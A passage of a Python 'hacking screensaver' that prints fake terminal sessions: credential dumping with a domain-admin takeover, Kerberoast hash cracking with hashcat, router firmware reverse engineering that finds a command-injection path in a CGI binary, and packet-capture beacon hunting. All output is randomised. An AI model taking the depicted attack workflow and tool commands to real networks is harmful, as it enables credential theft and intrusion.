+    sh.out(f"DefaultAccount:503:{lm}:{empty}:::", .05)
+    sh.out(f"WDAGUtilityAccount:504:{lm}:{hx(32)}:::", .8)
+    sh.out("[*] Dumping cached domain logon information (domain/username:hash)", .2)
+    for u in (w.da, w.users[2]):
+        sh.out(f"{w.dom.upper()}/{u}:$DCC2$10240#{u}#{hx(32)}: ({time.strftime('%Y-%m-%d %H:%M:%S', time.gmtime(sh.t.t - R.randint(3, 60) * 86400 - R.randint(0, 40000)))}+00:00)", .05)
+    sh.wait(.3, .8)
+    sh.out("[*] Dumping LSA Secrets", .3)
+    sh.out("[*] $MACHINE.ACC ", .05)
+    sh.out(f"{nb}\\SQL01$:aes256-cts-hmac-sha1-96:{hx(64)}")
+    sh.out(f"{nb}\\SQL01$:aes128-cts-hmac-sha1-96:{hx(32)}")
+    sh.out(f"{nb}\\SQL01$:{lm}:{hx(32)}:::", .1)
+    sh.out(f"[*] DPAPI_SYSTEM \ndpapi_machinekey:0x{hx(40)}\ndpapi_userkey:0x{hx(40)}", .1)
+    sh.out("[*] _SC_MSSQLSERVER ", .05)
+    sh.out(f"{nb}\\svc_sql:{w.sql_pw}", .1)
+    sh.out("[*] _SC_VeeamAgent ", .05)
+    sh.out(f"{nb}\\{w.da}:{w.da_pw}", .2)
+    sh.out("[*] Cleaning up... ", .8)
+    sh.out("[*] Stopping service RemoteRegistry", .4)
+    sh.cmd(f"nxc smb {w.dc} -u {w.da} -p '{w.da_pw}'", (4, 9))
+    sh.wait(1.2, 2)
+    nxc_info(sh, w, w.dc, "dc01")
+    sh.wait(.3, .7)
+    nxc(sh, w.dc, "dc01", "+", f"{w.dom}\\{w.da}:{w.da_pw} " + c("1;33", "(Pwn3d!)"))
+    sh.cmd("cat >> notes.md", (6, 14))
+    for ln in (f"{sh.t.fmt('%H:%M')} kerberoast svc_sql -> local admin sql01",
+               f"veeam agent on sql01 runs as {w.da} (DA), pw in LSA secrets",
+               "stop here, dcsync not in scope. call client in the morning"):
+        sh.wait(.8, 3)
+        sh.type(ln)
+        sh.out()
+    sh.wait(.5, 1)
+    sh.out("^D", end="\r\x1b[K")
+
+
+def crack(sh, w, h):
+    t0 = sh.t.t
+    started = sh.t.fmt("%a %b %e %H:%M:%S %Y")
+    rate = R.uniform(7.2e6, 9.6e6)
+    ks = 14344385 * 77
+    sh.wait(.4, .8)
+    sh.out("hashcat (v6.2.6) starting\n")
+    sh.wait(.8, 1.5)
+    sh.lines("""
+OpenCL API (OpenCL 3.0 PoCL 6.0  Linux, Release, RELOC, SPIR-V, LLVM 19, SLEEF, DISTRO, POCL_DEBUG) - Platform #1 [The pocl project]
+====================================================================================================================================
+* Device #1: cpu-haswell-AMD Ryzen 7 PRO 6850U with Radeon Graphics, 13771/27606 MB (4096 MB allocatable), 16MCU
+
+Minimum password length supported by kernel: 0
+Maximum password length supported by kernel: 256
+""")
+    sh.out()
+    sh.wait(.5, 1)
+    sh.lines("""
+Hashes: 1 digests; 1 unique digests, 1 unique salts
+Bitmaps: 16 bits, 65536 entries, 0x0000ffff mask, 262144 bytes, 5/13 rotates
+Rules: 77
+
+Optimizers applied:
+* Zero-Byte
+* Not-Iterated
+* Single-Hash
+* Single-Salt
+
+ATTENTION! Pure (unoptimized) backend kernels selected.
+Pure kernels can crack longer passwords, but drastically reduce performance.
+If you want to switch to optimized kernels, append -O to your commandline.
+See the above message to find out about the exact limits.
+
+Watchdog: Temperature abort trigger set to 90c
+
+Host memory required for this attack: 4 MB
+""")
+    sh.out()
+    sh.wait(1.5, 3)
+    sh.lines("""
+Dictionary cache hit:
+* Filename..: """ + f"/home/{sh.user}/lists/rockyou.txt" + """
+* Passwords.: 14344385
+* Bytes.....: 139921507
+* Keyspace..: 1104517645
+""")
+    sh.out()
+    t1 = sh.t.t
+
+    def status(st, last):
+        el = sh.t.t - t0
+        prog = int(rate * (sh.t.t - t1)) // 78848 * 78848
+        base = prog // 77
+        left = 0 if last else (ks - prog) / rate
+        eta = time.strftime("%a %b %e %H:%M:%S %Y", time.localtime(sh.t.t + left))
+        mins = lambda s: f"{int(s) // 60} min{'s' if s >= 120 else ''}, {int(s) % 60} secs" if s >= 60 else f"{int(s)} secs"
+        short = h[:h.index("*$") + 2 + 12] + "..." + h[-6:]
+        for k, v in (("Session", "hashcat"), ("Status", st), ("Hash.Mode", "13100 (Kerberos 5, etype 23, TGS-REP)"),
+                     ("Hash.Target", short), ("Time.Started", f"{started} ({mins(el)})"),
+                     ("Time.Estimated", f"{eta} ({mins(left)})"), ("Kernel.Feature", "Pure Kernel"),
+                     ("Guess.Base", f"File (/home/{sh.user}/lists/rockyou.txt)"),
+                     ("Guess.Mod", "Rules (/usr/share/hashcat/rules/best64.rule)"), ("Guess.Queue", "1/1 (100.00%)"),
+                     ("Speed.#1", f"{rate / 1e3 * R.uniform(.98, 1.02):>9.1f} kH/s ({R.uniform(7, 9):.2f}ms) @ Accel:1024 Loops:77 Thr:1 Vec:8"),
+                     ("Recovered", f"{int(last)}/1 ({int(last) * 100:.2f}%) Digests (total), {int(last)}/1 ({int(last) * 100:.2f}%) Digests (new)"),
+                     ("Progress", f"{prog}/{ks} ({prog / ks * 100:.2f}%)"), ("Rejected", f"0/{prog} (0.00%)"),
+                     ("Restore.Point", f"{base}/14344385 ({base / 14344385 * 100:.2f}%)"),
+                     ("Restore.Sub.#1", "Salt:0 Amplifier:0-77 Iteration:0-77"),
+                     ("Candidate.Engine", "Device Generator"),
+                     ("Hardware.Mon.#1", f"Temp: {R.randint(78, 88)}c Util: {R.randint(94, 99)}%")):
+            sh.out(f"{k:.<17}: {v}")
+        sh.out()
+
+    menu = "[s]tatus [p]ause [b]ypass [c]heckpoint [f]inish [q]uit => "
+    for _ in range(R.randint(2, 3)):
+        sh.out(menu, end="")
+        sh.wait(14, 26)
+        sh.out("s\n")
+        status("Running", False)
+    sh.out(menu, end="")
+    sh.wait(8, 24)
+    sh.out("\r\x1b[K" + h + ":" + w.sql_pw + "\n")
+    status("Cracked", True)
+    sh.out(f"Started: {started}")
+    sh.wait(.8, 1.2)
+    sh.out(f"Stopped: {sh.t.fmt('%a %b %e %H:%M:%S %Y')}")
+
+
+# -- campaign 2: taking router firmware apart -------------------
+def firmware(sh, w):
+    model = R.choice(["RX", "WN", "AP"]) + str(R.randint(12, 99)) + "00"
+    ver = f"{R.randint(1, 3)}.{R.randint(0, 9)}.{R.randint(1, 30)}"
+    fw = f"{model}_v{ver}.bin"
+    built = time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(sh.t.t - R.randint(300, 900) * 86400 - R.randint(0, 40000)))
+    ksz = R.randint(1500000, 1800000)
+    sq = 1835008
+    ssz = R.randint(6100000, 7900000)
+    size = sq + (ssz // 65536 + 1) * 65536
+    sh.cd(f"cd ~/re/«{model.lower()}»", f"~/re/{model.lower()}")
+    sh.cmd("ls -l")
+    day = time.strftime("%b %e %H:%M", time.localtime(sh.t.t - 90000))
+    sh.lines(f"total {size // 1024 + 4}\n-rw-r--r--. 1 {sh.user} {sh.user} {size} {day} {fw}\n-rw-r--r--. 1 {sh.user} {sh.user}     {R.randint(100, 900)} {day} notes.md")
+    sh.cmd(f"sha256sum {fw[:3]}«{fw[3:]}»")
+    sh.wait(.05, .1)
+    sh.out(f"{hx(64)}  {fw}")
+    sh.cmd(f"binwalk -e {fw[:3]}«{fw[3:]}»")
+    sh.wait(1, 2)
+    sh.out("\nDECIMAL       HEXADECIMAL     DESCRIPTION\n" + "-" * 80)
+    sh.wait(.3, .6)
+    sh.out(f"0             0x0             uImage header, header size: 64 bytes, header CRC: 0x{hx(8).upper()}, created: {built}, image size: {ksz} bytes, Data Address: 0x80008000, Entry Point: 0x80008000, data CRC: 0x{hx(8).upper()}, OS: Linux, CPU: ARM, image type: OS Kernel Image, compression type: none, image name: \"Linux-4.4.60\"")
+    sh.wait(.6, 1.6)
+    x = R.randint(14000, 19000)
+    sh.out(f"{x:<14}{hex(x).upper().replace('0X', '0x'):<16}gzip compressed data, maximum compression, from Unix, last modified: 1970-01-01 00:00:00 (null date)")
+    sh.wait(1, 2)
+    sh.out(f"{sq:<14}{'0x1C0000':<16}Squashfs filesystem, little endian, version 4.0, compression:xz, size: {ssz} bytes, {R.randint(1100, 1900)} inodes, blocksize: 262144 bytes, created: {built}")
+    sh.wait(1, 2)
+    sh.out()
+    sh.cmd(f"cd _{fw[:3]}«{fw[3:]}.extracted/squashfs-root/» && ls")
+    sh.cwd += f"/_{fw}.extracted/squashfs-root"
+    sh.out(ls_dirs(["bin/", "dev/", "etc/", "lib/", "mnt/", "overlay/", "proc/", "rom/", "root/", "sbin/", "sys/", "tmp/", "usr/", "var/", "www/"]))
+    sh.cmd("cat etc/passwd etc/shadow", (3, 6))
+    salt = "".join(R.choice("abcdefghijkmnpqrstuvwxyzABCDEFGH23456789") for _ in range(8))
+    md = "".join(R.choice("abcdefghijkmnpqrstuvwxyzABCDEFGHJKLM./0123456789") for _ in range(22))
+    sh.lines(f"""
+root:x:0:0:root:/root:/bin/ash
+daemon:*:1:1:daemon:/var:/bin/false
+network:*:101:101:network:/var:/bin/false
+nobody:*:65534:65534:nobody:/var:/bin/false
+support:x:0:0:support:/tmp:/bin/ash
+root:$1${salt}${md}:18262:0:99999:7:::
+daemon:*:0:0:99999:7:::
+network:*:0:0:99999:7:::
+nobody:*:0:0:99999:7:::
+support:$1${salt[::-1]}${md[::-1]}:18262:0:99999:7:::""")
+    sh.cmd("echo '- second uid 0 account: support' >> ../../notes.md", (4, 9))
+    sh.cmd("find . -name '*.cgi' -o -name '*httpd*' | xargs file")
+    sh.wait(.1, .3)
+    arm = "ELF 32-bit LSB executable, ARM, EABI5 version 1 (SYSV), dynamically linked, interpreter /lib/ld-musl-arm.so.1, stripped"
+    sh.lines(f"""
+./etc/init.d/uhttpd:         POSIX shell script, ASCII text executable
+./usr/sbin/uhttpd:           {arm}
+./www/cgi-bin/diag.cgi:      {arm}
+./www/cgi-bin/luci.cgi:      Lua script, ASCII text executable
+./www/cgi-bin/upload.cgi:    {arm}""")
+    sh.cmd("strings -n 6 www/cgi-bin/di«ag.cgi» | grep -iE 'ping|sh|%s|/tmp'", (3, 7))
+    sh.lines("ping -c 4 %s > /tmp/diag.out 2>&1\ntraceroute -m 15 %s > /tmp/diag.out 2>&1\n/tmp/diag.out\npublish_result\nQUERY_STRING")
+    sh.cmd("arm-linux-gnu-objdump -T www/cgi-bin/diag.cgi | grep -E 'system|popen|sprintf|getenv|strstr'", (4, 9))
+    sh.lines("""
+00000000      DF *UND*  00000000              snprintf
+00000000      DF *UND*  00000000              getenv
+00000000      DF *UND*  00000000              system
+00000000      DF *UND*  00000000              strstr""")
+    a = 0x10000 + R.randint(0x600, 0x1f00) // 4 * 4
+    sh.cmd(f"arm-linux-gnu-objdump -d --no-show-raw-insn --start-address={a:#x} www/cgi-bin/diag.cgi | head -60", (4, 9))
+    sh.wait(.1, .3)
+    sh.out("\nwww/cgi-bin/diag.cgi:     file format elf32-littlearm\n\n\nDisassembly of section .text:\n")
+    sh.out(f"{a:08x} <.text+{a - 0x10560:#x}>:")
+    plt = lambda n: f"{0x10400 + n * 12:x} <{('getenv', 'strstr', 'snprintf', 'system', 'fopen', 'strchr')[n]}@plt>"
+    ins = [("push", "{r4, r5, r6, lr}"), ("sub", "sp, sp, #264\t@ 0x108"), ("ldr", "r0, [pc, #100]\t@ {:x}|27"),
+           ("bl", plt(0)), ("subs", "r4, r0, #0"), ("beq", "{:x}|25"), ("ldr", "r1, [pc, #88]\t@ {:x}|28"),
+           ("bl", plt(1)), ("cmp", "r0, #0"), ("beq", "{:x}|25"), ("add", "r5, r0, #5"), ("mov", "r1, #38\t@ 0x26"),
+           ("mov", "r0, r5"), ("bl", plt(5)), ("cmp", "r0, #0"), ("movne", "r3, #0"), ("strbne", "r3, [r0]"),
+           ("mov", "r3, r5"), ("ldr", "r2, [pc, #44]\t@ {:x}|29"), ("mov", "r1, #256\t@ 0x100"), ("mov", "r0, sp"),
+           ("bl", plt(2)), ("mov", "r0, sp"), ("bl", plt(3)), ("b", "{:x}|26"), ("mvn", "r0, #0"),
+           ("add", "sp, sp, #264\t@ 0x108"), ]
+    # epilogue + literal pool: fix maps each ldr to its word after 'pop'
+    ins.append(("pop", "{r4, r5, r6, pc}"))
+    fix = {2: 28, 6: 29, 18: 30}
+    for i, (op, arg) in enumerate(ins):
+        if "|" in arg:
+            txt, tgt = arg.split("|")
+            tgt = fix.get(i, int(tgt))
+            txt = re.sub(r"#\d+", f"#{(tgt - i - 2) * 4}", txt)
+            arg = txt.format(a + tgt * 4)
+        sh.out(f"   {a + i * 4:x}:\t{op}\t{arg}")
+    for i, off in enumerate((0x1a4, 0x1b4, 0x1bc)):
+        sh.out(f"   {a + (28 + i) * 4:x}:\t.word\t0x{0x11000 + off:08x}")
+    sh.cmd("cat >> ../../notes.md", (12, 25))
+    for ln in (f"diag.cgi @ {a:#x}: host= param goes from QUERY_STRING to snprintf to system()",
+               "cut at '&', no other filtering. need to check if auth is done in uhttpd or not at all"):
+        sh.wait(1, 3)
+        sh.type(ln)
+        sh.out()
+    sh.wait(.5, 1)
+    sh.cmd("grep -rn cgi etc/config/«uhttpd»", (2, 5))
+    sh.out(f"{c('32', '20')}{c('36', ':')}\toption {c('1;31', 'cgi')}_prefix\t'/{c('1;31', 'cgi')}-bin'")
+    sh.cmd("grep -rnE 'auth|realm' etc/config/uhttpd", (2, 5))
+    sh.cmd("cp /usr/bin/qemu-arm-static . && sudo chroot . ./qemu-arm-static /usr/sbin/uhttpd -f -p 8080 -h /www", (5, 10))
+    sh.secret(f"[sudo] password for {sh.user}: ")
+    sh.sudo_until = sh.t.t + 300
+    sh.out("nvram_open: /dev/nvram: No such file or directory", .3)
+    sh.out("uhttpd: failed to read board config, using defaults")
+    sh.wait(14, 28)
+    sh.out("^C")
+    sh.cd("cd ../..", f"~/re/{model.lower()}")
+    sh.cmd("echo '- runs under qemu, nvram stub needed. diag.cgi reachable without login' >> notes.md", (2, 5))
+
+
+# -- campaign 3: suspicious traffic in a capture ----------------------------
+def capture(sh, w):
+    host = f"{w.net}.{R.randint(100, 250)}"
+    pc = f"ws-{R.randint(100, 499)}"
+    bad = R.choice(["cdn-telemetry", "sync-metrics", "static-assets", "update-relay"]) + ".example"
+    dst = R.choice(["203.0.113.", "198.51.100."]) + str(R.randint(4, 250))
+    period = R.choice([30, 60, 45])
+    base = sh.t.t - 86400 - R.randint(0, 20000)
+    cap = f"{pc}-{time.strftime('%m%d', time.localtime(base))}.pcapng"
+    sh.cd("cd ~/cases/«" + w.org + "»", "~/cases/" + w.org)
+    sh.cmd(f"capinfos -Tmu {cap}", abort=True)
+    sh.cmd(f"capinfos -cuae {cap}", (1, 2))
+    sh.wait(.6, 1.2)
+    span = R.randint(6400, 7200)
+    stamp = lambda s: time.strftime("%Y-%m-%d %H:%M:%S", time.localtime(s)) + f".{R.randint(0, 999999999):09d}"
+    sh.lines(f"""
+File name:           {cap}
+Number of packets:   {R.randint(180, 420)} k
+Capture duration:    {span}.{R.randint(100000000, 999999999)} seconds
+First packet time:   {stamp(base)}
+Last packet time:    {stamp(base + span)}""")
+    sh.cmd(f"tshark -r {cap} -q -z conv,ip | head -16", (2, 5))
+    sh.wait(2.5, 5)
+    n = span // period
+    sh.lines("""
+================================================================================
+IPv4 Conversations
+Filter:<No Filter>
+                                               |       <-      | |       ->      | |     Total     |    Relative    |   Duration   |
+                                               | Frames  Bytes | | Frames  Bytes | | Frames  Bytes |      Start     |              |""")
+    rows = [(host, w.ip["fs01"], R.randint(60000, 90000)), (host, w.dc, R.randint(9000, 20000)),
+            (host, dst, n * 14)]
+    rows += [(host, w.ip[h], R.randint(300, 2500)) for h in ("wsus01", "print01", "sql01")]
+    for s, d, fr in sorted(rows, key=lambda r: -r[2]):
+        x = int(fr * R.uniform(.45, .55))
+        kb = lambda k, m: f"{k * m // 1000} kB"
+        b1, b2 = R.randint(180, 900), R.randint(120, 500)
+        sh.out(f"{s:<20} <-> {d:<20}  {x:>7} {kb(x, b1):>8} {fr - x:>8} {kb(fr - x, b2):>8} {fr:>8} {(x * b1 + (fr - x) * b2) // 1000:>5} kB {R.uniform(.1, 30):>14.6f} {span - R.uniform(20, 90):>14.4f}")
+    sh.cmd(f"tshark -r {cap} -Y 'ip.dst=={dst} && tls.handshake.type==1' -T fields -e frame.time_relative -e tls.handshake.extensions_server_name | head -20", (5, 11))
+    sh.wait(2.5, 4.5)
+    t = R.uniform(5, 40)
+    ts = []
+    for _ in range(20):
+        ts.append(t)
+        sh.out(f"{t:.9f}\t{bad}")
+        t += period + R.uniform(-1.4, 1.4)
+    sh.cmd(f"«tshark -r {cap} -Y 'ip.dst=={dst} && tls.handshake.type==1' -T fields -e frame.time_relative» | awk 'NR>1{{d=$1-p; s+=d; q+=d*d; n++}} {{p=$1}} END{{m=s/n; print n, m, sqrt(q/n-m*m)}}'", (6, 12))
+    sh.wait(2.5, 4.5)
+    sh.out(f"{n - 2} {period + R.uniform(-.02, .02):.4f} {R.uniform(.78, .84):.6f}")
+    ja3 = hx(32)
+    sh.cmd(f"«tshark -r {cap} -Y 'ip.dst=={dst} && tls.handshake.type==1' -T fields -e »tls.handshake.ja3 | sort | uniq -c", (4, 9))
+    sh.wait(2.5, 4.5)
+    sh.out(f"{n - 1:>7} {ja3}")
+    sh.cmd(f"tshark -r {cap} -Y 'dns.qry.name contains \"{bad.split('.')[0]}\"' | head -6", (3, 7))
+    sh.wait(2.5, 4.5)
+    fr, tt = R.randint(200, 900), ts[0] - .08
+    for i in range(3):
+        q = hx(4)
+        sh.out(f"{fr:>6} {tt:>12.6f} {host} → {w.dc} DNS {len(bad) + 60} Standard query 0x{q} A {bad}")
+        sh.out(f"{fr + 1:>6} {tt + .021:>12.6f} {w.dc} → {host} DNS {len(bad) + 76} Standard query response 0x{q} A {bad} A {dst}")
+        fr += R.randint(4000, 9000)
+        tt += 600 + R.uniform(0, period)
+    sh.cmd(f"zcat fw-*.log.gz | grep {dst} | awk '{{print $5}}' | sort | uniq -c | sort -rn", (6, 12))
+    sh.wait(3, 6)
+    others = [f"{w.net}.{R.randint(100, 250)}" for _ in range(2)]
+    for cnt, src in sorted([(n * 11, host), (R.randint(200, 900), others[0]), (R.randint(12, 90), others[1])], reverse=True):
+        sh.out(f"{cnt:>7} SRC={src}")
+    sh.cmd("vi«m» iocs.csv", (3, 6), abort=True)
+    sh.cmd("cat >> iocs.csv", (1, 3))
+    for ln in (f"domain,{bad},beacon {period}s jitter <1s", f"ip,{dst},443/tcp", f"ja3,{ja3},single client", f"host,{others[0]},same dst - check"):
+        sh.wait(.6, 2)
+        sh.type(ln.replace(ja3, f"«{ja3}»"))
+        sh.out()
+    sh.wait(.4, 1)
+    sh.cmd("git commit -qam 'iocs from " + pc + "' && git log --oneline -1", (2, 4))
+    sh.out(c("33", hx(7) + " (") + c("1;36", "HEAD") + c("33", " -> ") + c("1;32", "main") + c("33", ")") + f" iocs from {pc}")
+
+
+def pentest(sh, w):
+    web(sh, w)
+    domain(sh, w)
+
+
+def run(sh):
+    last = None
+    while True:
+        job = R.choice([j for j in (pentest, firmware, capture) if j is not last])
+        last = job
+        job(sh, World())
+        sh.prompt()                      # coffee break
+        sh.wait(20, 50)
+        sh.out()
+        sh.cd("cd", "~")
+        sh.clear()
+
+
+def main():
+    ap = argparse.ArgumentParser(description="Realistic hacking screensaver. Everything is fake; any key quits.")
+    ap.add_argument("--speed", type=float, default=1.0, help="speed factor (default 1.0)")
+    ap.add_argument("--user", default=getpass.getuser(), help="username shown in the prompt")
+    ap.add_argument("--host", default=socket.gethostname().split(".")[0], help="hostname shown in the prompt")
+    ap.add_argument("--classic", action="store_true", help="old-style prompt: [user@host dir]$")
+    ap.add_argument("--seed", type=int, help="fixed random seed")
+    a = ap.parse_args()
+    if a.speed <= 0:
+        ap.error("--speed must be greater than 0")
+    if not (sys.stdin.isatty() and sys.stdout.isatty()):
+        sys.exit("nightshift: needs a terminal")
+    R.seed(a.seed)
+    fd = sys.stdin.fileno()
+    old = termios.tcgetattr(fd)
+
+    def stop(*_):
+        raise Quit
+
+    for s in (signal.SIGTERM, signal.SIGHUP):
+        signal.signal(s, stop)
+    try:
+        tty.setcbreak(fd)
+        m = termios.tcgetattr(fd)
+        m[3] &= ~termios.ISIG            # ^C and ^Z are just "any key" too
+        termios.tcsetattr(fd, termios.TCSANOW, m)
+        os_write("\x1b[?1049h\x1b[H\x1b[2J")
+        run(Shell(Term(a.speed), a.user, a.host, a.classic))
+    except (Quit, KeyboardInterrupt):
+        pass
+    finally:
+        time.sleep(.03)                  # swallow the rest of an escape sequence
+        termios.tcsetattr(fd, termios.TCSAFLUSH, old)
+        os_write("\x1b[0m\x1b[?1049l")
+
+
+if __name__ == "__main__":
+    main()
